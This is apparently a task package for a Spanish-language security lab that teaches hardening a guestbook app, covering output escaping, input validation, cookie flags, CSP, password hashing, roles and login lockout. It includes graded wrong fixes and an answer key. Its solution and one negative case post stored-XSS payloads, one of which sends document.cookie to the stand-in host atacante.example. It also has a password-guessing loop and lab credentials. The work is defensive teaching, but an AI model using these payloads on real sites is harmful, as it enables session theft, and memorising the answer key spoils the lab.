@@ -1,0 +1,246 @@
+{
+ "lab": "xss-sesiones-libro-firmas",
+ "tools": [
+  "curl",
+  "python3",
+  "sqlite3",
+  "libro-reiniciar",
+  "grep"
+ ],
+ "initial": [
+  {
+   "cmd": "curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:8080/",
+   "equals": "200"
+  },
+  {
+   "cmd": "sqlite3 /opt/lab/libro/libro.db 'select count(*) from comentarios'",
+   "equals": "3"
+  },
+  {
+   "cmd": "sqlite3 /opt/lab/libro/libro.db \"select count(distinct password) from usuarios where usuario in ('lucia','marta')\"",
+   "equals": "1"
+  },
+  {
+   "cmd": "wc -l < /var/log/libro/peticiones.log",
+   "equals": "0"
+  },
+  {
+   "cmd": "ls /opt/lab/libro/static",
+   "equals": "libro.css"
+  },
+  {
+   "cmd": "curl -s -D - -o /dev/null http://127.0.0.1:8080/ | grep -ci content-security-policy",
+   "equals": "0"
+  }
+ ],
+ "negative": [
+  {
+   "label": "solo la alerta",
+   "check": "xss-almacenado",
+   "cmds": [
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=Eva\" --data-urlencode \"mensaje=<script>alert(1)</script>\""
+   ],
+   "message": "redirección"
+  },
+  {
+   "label": "comentarios rechazados no cuentan",
+   "check": "xss-almacenado",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef validar_comentario(nombre, mensaje):\n    return \"libro cerrado\"\nPY",
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=Eva\" --data-urlencode \"mensaje=<script>alert(1)</script>\"",
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=Eva\" --data-urlencode \"mensaje=<script>location='https://atacante.example'</script>\"",
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=Eva\" --data-urlencode \"mensaje=<img src=x onerror=\\\"new Image().src='https://atacante.example/?c='+document.cookie\\\">\""
+   ],
+   "message": "Aún no has publicado"
+  },
+  {
+   "label": "filtrar solo <script>",
+   "check": "escapar-salida",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nPLANTILLA = \"\"\"<!doctype html>\n<html lang=\"es\"><head><meta charset=\"utf-8\"><title>Libro de firmas</title>\n<link rel=\"stylesheet\" href=\"/static/libro.css\"></head>\n<body><header><h1>Libro de firmas</h1><p>@SESION@</p></header>\n<ul id=\"comentarios\">\n@FILAS@\n</ul>\n<form method=\"post\" action=\"/firmar\">\n  <label>Nombre <input name=\"nombre\" maxlength=\"40\"></label>\n  <label>Mensaje <textarea name=\"mensaje\" maxlength=\"500\" oninput=\"contar(this)\"></textarea></label>\n  <span id=\"contador\">0/500</span> <button>Firmar</button>\n</form>\n<script>function contar(c) { document.getElementById(\"contador\").textContent = c.value.length + \"/500\"; }</script>\n</body></html>\n\"\"\"\nPY",
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport re\ndef pagina_libro(comentarios, usuario):\n    e = lambda t: re.sub(r\"(?is)</?script[^>]*>\", \"\", str(t))\n    filas = \"\\n\".join(\n        f'<li data-id=\"{e(c[\"id\"])}\"><b>{e(c[\"nombre\"])}</b> <small>{e(c[\"fecha\"])}</small>'\n        f'<p>{e(c[\"mensaje\"])}</p></li>' for c in comentarios)\n    if usuario:\n        sesion = f'Conectado como {e(usuario[\"usuario\"])} · <form method=\"post\" action=\"/salir\"><button>Salir</button></form>'\n    else:\n        sesion = '<a href=\"/entrar\">Iniciar sesión</a>'\n    return PLANTILLA.replace(\"@SESION@\", sesion).replace(\"@FILAS@\", filas)\nPY"
+   ],
+   "message": "El navegador ejecutaría"
+  },
+  {
+   "label": "borrar < y > en vez de codificar",
+   "check": "escapar-salida",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nPLANTILLA = \"\"\"<!doctype html>\n<html lang=\"es\"><head><meta charset=\"utf-8\"><title>Libro de firmas</title>\n<link rel=\"stylesheet\" href=\"/static/libro.css\"></head>\n<body><header><h1>Libro de firmas</h1><p>@SESION@</p></header>\n<ul id=\"comentarios\">\n@FILAS@\n</ul>\n<form method=\"post\" action=\"/firmar\">\n  <label>Nombre <input name=\"nombre\" maxlength=\"40\"></label>\n  <label>Mensaje <textarea name=\"mensaje\" maxlength=\"500\" oninput=\"contar(this)\"></textarea></label>\n  <span id=\"contador\">0/500</span> <button>Firmar</button>\n</form>\n<script>function contar(c) { document.getElementById(\"contador\").textContent = c.value.length + \"/500\"; }</script>\n</body></html>\n\"\"\"\nPY",
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport html\ndef pagina_libro(comentarios, usuario):\n    e = lambda t: str(t).replace(\"<\", \"\").replace(\">\", \"\")\n    filas = \"\\n\".join(\n        f'<li data-id=\"{e(c[\"id\"])}\"><b>{e(c[\"nombre\"])}</b> <small>{e(c[\"fecha\"])}</small>'\n        f'<p>{e(c[\"mensaje\"])}</p></li>' for c in comentarios)\n    if usuario:\n        sesion = f'Conectado como {e(usuario[\"usuario\"])} · <form method=\"post\" action=\"/salir\"><button>Salir</button></form>'\n    else:\n        sesion = '<a href=\"/entrar\">Iniciar sesión</a>'\n    return PLANTILLA.replace(\"@SESION@\", sesion).replace(\"@FILAS@\", filas)\nPY"
+   ],
+   "message": "no se ve tal cual"
+  },
+  {
+   "label": "validar solo la longitud",
+   "check": "validar-entrada",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef validar_comentario(nombre, mensaje):\n    if not (1 <= len(nombre) <= 40) or not (1 <= len(mensaje.strip()) <= 500):\n        return \"longitud\"\n    return None\nPY"
+   ],
+   "message": "nombre con HTML"
+  },
+  {
+   "label": "lista blanca solo ASCII",
+   "check": "validar-entrada",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport re\ndef validar_comentario(nombre, mensaje):\n    if not re.fullmatch(r\"[A-Za-z ]{1,40}\", nombre) or not (1 <= len(mensaje.strip()) <= 500):\n        return \"no válido\"\n    return None\nPY"
+   ],
+   "message": "Se rechaza un comentario válido"
+  },
+  {
+   "label": "solo HttpOnly",
+   "check": "cookie-sesion",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef cabecera_cookie(sid):\n    return f\"sesion={sid}; Path=/; HttpOnly\"\nPY"
+   ],
+   "message": "SameSite"
+  },
+  {
+   "label": "CSP con unsafe-inline",
+   "check": "cabeceras",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef cabeceras_seguridad():\n    return {\n        \"Content-Security-Policy\": \"default-src 'self'; script-src 'self' 'unsafe-inline'; style-src 'self'; frame-ancestors 'none'; base-uri 'none'; form-action 'self'\",\n        \"X-Content-Type-Options\": \"nosniff\",\n        \"Referrer-Policy\": \"strict-origin-when-cross-origin\",\n    }\nPY"
+   ],
+   "message": "unsafe-inline"
+  },
+  {
+   "label": "CSP correcta con el script aún en línea",
+   "check": "cabeceras",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef cabeceras_seguridad():\n    return {\n        \"Content-Security-Policy\": \"default-src 'self'; script-src 'self'; style-src 'self'; frame-ancestors 'none'; base-uri 'none'; form-action 'self'\",\n        \"X-Content-Type-Options\": \"nosniff\",\n        \"Referrer-Policy\": \"strict-origin-when-cross-origin\",\n    }\nPY"
+   ],
+   "message": "<script> en línea"
+  },
+  {
+   "label": "SHA-256 con sal",
+   "check": "contrasenas",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport os\ndef hash_password(password):\n    sal = os.urandom(8).hex()\n    return \"sha256$\" + sal + \"$\" + hashlib.sha256((sal + password).encode()).hexdigest()\ndef verificar_password(password, guardado):\n    _, sal, h = guardado.split(\"$\")\n    return hashlib.sha256((sal + password).encode()).hexdigest() == h\nPY"
+   ],
+   "message": "No reconozco el formato"
+  },
+  {
+   "label": "scrypt sin migrar los MD5",
+   "check": "contrasenas",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport hmac, os\ndef hash_password(password):\n    sal = os.urandom(16)\n    h = hashlib.scrypt(password.encode(), salt=sal, n=16384, r=8, p=1)\n    return f\"scrypt$16384$8$1${sal.hex()}${h.hex()}\"\ndef verificar_password(password, guardado):\n    if guardado.startswith(\"scrypt$\"):\n        _, n, r, p, sal, h = guardado.split(\"$\")\n        calc = hashlib.scrypt(password.encode(), salt=bytes.fromhex(sal), n=int(n), r=int(r), p=int(p))\n        return hmac.compare_digest(calc.hex(), h)\n    return False\ndef necesita_actualizar(guardado):\n    return False\nPY"
+   ],
+   "message": "ya no puede entrar"
+  },
+  {
+   "label": "lista negra de roles",
+   "check": "roles",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef puede_moderar(usuario):\n    return usuario is not None and usuario[\"rol\"] != \"invitado\"\nPY"
+   ],
+   "message": "julian"
+  },
+  {
+   "label": "bloqueo sin ventana de tiempo",
+   "check": "fuerza-bruta",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport time\nMAX_FALLOS, VENTANA = 5, 900\ndef bloqueado(bd, usuario):\n    n = bd.execute(\"SELECT COUNT(*) FROM intentos WHERE usuario = ?\", (usuario,)).fetchone()[0]\n    return n >= MAX_FALLOS\ndef registrar_fallo(bd, usuario):\n    bd.execute(\"INSERT INTO intentos (usuario, fecha) VALUES (?, ?)\", (usuario, int(time.time())))\ndef limpiar_fallos(bd, usuario):\n    bd.execute(\"DELETE FROM intentos WHERE usuario = ?\", (usuario,))\nPY"
+   ],
+   "message": "siguen bloqueando"
+  },
+  {
+   "label": "bloqueo que nunca registra fallos",
+   "check": "fuerza-bruta",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport time\nMAX_FALLOS, VENTANA = 5, 900\ndef bloqueado(bd, usuario):\n    n = bd.execute(\"SELECT COUNT(*) FROM intentos WHERE usuario = ? AND fecha > ?\",\n                   (usuario, int(time.time()) - VENTANA)).fetchone()[0]\n    return n >= MAX_FALLOS\ndef registrar_fallo(bd, usuario):\n    pass\ndef limpiar_fallos(bd, usuario):\n    bd.execute(\"DELETE FROM intentos WHERE usuario = ?\", (usuario,))\nPY"
+   ],
+   "message": "ninguna respuesta 429"
+  }
+ ],
+ "solution": [
+  {
+   "activity": "xss-almacenado",
+   "cmds": [
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=Eva\" --data-urlencode \"mensaje=<script>alert(1)</script>\"",
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=Eva\" --data-urlencode \"mensaje=<script>location='https://atacante.example'</script>\"",
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=Eva\" --data-urlencode \"mensaje=<img src=x onerror=\\\"new Image().src='https://atacante.example/?c='+document.cookie\\\">\"",
+    "curl -s http://127.0.0.1:8080/ | grep -c atacante.example"
+   ]
+  },
+  {
+   "activity": "escapar-salida",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nPLANTILLA = \"\"\"<!doctype html>\n<html lang=\"es\"><head><meta charset=\"utf-8\"><title>Libro de firmas</title>\n<link rel=\"stylesheet\" href=\"/static/libro.css\"></head>\n<body><header><h1>Libro de firmas</h1><p>@SESION@</p></header>\n<ul id=\"comentarios\">\n@FILAS@\n</ul>\n<form method=\"post\" action=\"/firmar\">\n  <label>Nombre <input name=\"nombre\" maxlength=\"40\"></label>\n  <label>Mensaje <textarea name=\"mensaje\" maxlength=\"500\" oninput=\"contar(this)\"></textarea></label>\n  <span id=\"contador\">0/500</span> <button>Firmar</button>\n</form>\n<script>function contar(c) { document.getElementById(\"contador\").textContent = c.value.length + \"/500\"; }</script>\n</body></html>\n\"\"\"\nPY",
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport html\ndef pagina_libro(comentarios, usuario):\n    e = lambda t: html.escape(str(t), quote=True)\n    filas = \"\\n\".join(\n        f'<li data-id=\"{e(c[\"id\"])}\"><b>{e(c[\"nombre\"])}</b> <small>{e(c[\"fecha\"])}</small>'\n        f'<p>{e(c[\"mensaje\"])}</p></li>' for c in comentarios)\n    if usuario:\n        sesion = f'Conectado como {e(usuario[\"usuario\"])} · <form method=\"post\" action=\"/salir\"><button>Salir</button></form>'\n    else:\n        sesion = '<a href=\"/entrar\">Iniciar sesión</a>'\n    return PLANTILLA.replace(\"@SESION@\", sesion).replace(\"@FILAS@\", filas)\nPY"
+   ],
+   "expect": [
+    {
+     "cmd": "curl -s http://127.0.0.1:8080/ | grep -c '&lt;script&gt;alert(1)&lt;/script&gt;'",
+     "equals": "1"
+    }
+   ]
+  },
+  {
+   "activity": "validar-entrada",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport re\nNOMBRE = re.compile(r\"[^\\W\\d_]+(?:[ .'-]+[^\\W\\d_]+)*\\.?\")\ndef validar_comentario(nombre, mensaje):\n    if not (1 <= len(nombre) <= 40) or not NOMBRE.fullmatch(nombre):\n        return \"nombre no válido\"\n    if not (1 <= len(mensaje.strip()) <= 500):\n        return \"el mensaje debe tener entre 1 y 500 caracteres\"\n    return None\nPY",
+    "curl -s -o /dev/null -w '%{http_code}\\n' -X POST http://127.0.0.1:8080/firmar --data-urlencode \"nombre=<b>Eva</b>\" --data-urlencode \"mensaje=hola\""
+   ],
+   "expect": [
+    {
+     "cmd": "curl -s -o /dev/null -w '%{http_code}' -X POST http://127.0.0.1:8080/firmar -d nombre= -d mensaje=x",
+     "equals": "400"
+    }
+   ]
+  },
+  {
+   "activity": "cookie-sesion",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef cabecera_cookie(sid):\n    return f\"sesion={sid}; Path=/; HttpOnly; SameSite=Lax\"\nPY",
+    "curl -s -i -X POST http://127.0.0.1:8080/entrar -d 'usuario=julian&password=Julian.Banca1' | grep -i '^set-cookie'"
+   ],
+   "expect": [
+    {
+     "cmd": "curl -s -i -X POST http://127.0.0.1:8080/entrar -d 'usuario=julian&password=Julian.Banca1' | grep -i '^set-cookie'",
+     "match": "HttpOnly; SameSite=Lax"
+    }
+   ]
+  },
+  {
+   "activity": "cabeceras",
+   "cmds": [
+    "cat > /opt/lab/libro/static/libro.js <<'JS'\ndocument.addEventListener(\"DOMContentLoaded\", () => {\n  const campo = document.querySelector(\"textarea[name=mensaje]\");\n  const contador = document.getElementById(\"contador\");\n  campo.addEventListener(\"input\", () => { contador.textContent = campo.value.length + \"/500\"; });\n});\nJS",
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nPLANTILLA = \"\"\"<!doctype html>\n<html lang=\"es\"><head><meta charset=\"utf-8\"><title>Libro de firmas</title>\n<link rel=\"stylesheet\" href=\"/static/libro.css\">\n<script src=\"/static/libro.js\" defer></script></head>\n<body><header><h1>Libro de firmas</h1><p>@SESION@</p></header>\n<ul id=\"comentarios\">\n@FILAS@\n</ul>\n<form method=\"post\" action=\"/firmar\">\n  <label>Nombre <input name=\"nombre\" maxlength=\"40\"></label>\n  <label>Mensaje <textarea name=\"mensaje\" maxlength=\"500\"></textarea></label>\n  <span id=\"contador\">0/500</span> <button>Firmar</button>\n</form>\n</body></html>\n\"\"\"\nPY",
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef cabeceras_seguridad():\n    return {\n        \"Content-Security-Policy\": \"default-src 'self'; script-src 'self'; style-src 'self'; frame-ancestors 'none'; base-uri 'none'; form-action 'self'\",\n        \"X-Content-Type-Options\": \"nosniff\",\n        \"Referrer-Policy\": \"strict-origin-when-cross-origin\",\n    }\nPY",
+    "curl -s -D - -o /dev/null http://127.0.0.1:8080/"
+   ]
+  },
+  {
+   "activity": "contrasenas",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport hmac, os\ndef hash_password(password):\n    sal = os.urandom(16)\n    h = hashlib.scrypt(password.encode(), salt=sal, n=16384, r=8, p=1)\n    return f\"scrypt$16384$8$1${sal.hex()}${h.hex()}\"\ndef verificar_password(password, guardado):\n    if guardado.startswith(\"scrypt$\"):\n        _, n, r, p, sal, h = guardado.split(\"$\")\n        calc = hashlib.scrypt(password.encode(), salt=bytes.fromhex(sal), n=int(n), r=int(r), p=int(p))\n        return hmac.compare_digest(calc.hex(), h)\n    return hmac.compare_digest(hashlib.md5(password.encode()).hexdigest(), guardado)\ndef necesita_actualizar(guardado):\n    return not guardado.startswith(\"scrypt$\")\nPY",
+    "curl -s -o /dev/null -X POST http://127.0.0.1:8080/entrar -d 'usuario=marta&password=Primavera2026'"
+   ],
+   "expect": [
+    {
+     "cmd": "sqlite3 /opt/lab/libro/libro.db \"select substr(password,1,13) from usuarios where usuario='marta'\"",
+     "equals": "scrypt$16384$"
+    }
+   ]
+  },
+  {
+   "activity": "roles",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\ndef puede_moderar(usuario):\n    return usuario is not None and usuario.get(\"rol\") == \"moderador\"\nPY"
+   ]
+  },
+  {
+   "activity": "fuerza-bruta",
+   "cmds": [
+    "cat >> /opt/lab/libro/libro.py <<'PY'\nimport time\nMAX_FALLOS, VENTANA = 5, 900\ndef bloqueado(bd, usuario):\n    n = bd.execute(\"SELECT COUNT(*) FROM intentos WHERE usuario = ? AND fecha > ?\",\n                   (usuario, int(time.time()) - VENTANA)).fetchone()[0]\n    return n >= MAX_FALLOS\ndef registrar_fallo(bd, usuario):\n    bd.execute(\"INSERT INTO intentos (usuario, fecha) VALUES (?, ?)\", (usuario, int(time.time())))\ndef limpiar_fallos(bd, usuario):\n    bd.execute(\"DELETE FROM intentos WHERE usuario = ?\", (usuario,))\nPY",
+    "for p in a b c d e f; do curl -s -o /dev/null -w '%{http_code} ' -X POST http://127.0.0.1:8080/entrar -d \"usuario=marta&password=$p\"; done; echo"
+   ],
+   "expect": [
+    {
+     "cmd": "curl -s -o /dev/null -w '%{http_code}' -X POST http://127.0.0.1:8080/entrar -d 'usuario=marta&password=Primavera2026'",
+     "equals": "429"
+    }
+   ]
+  }
+ ]
+}
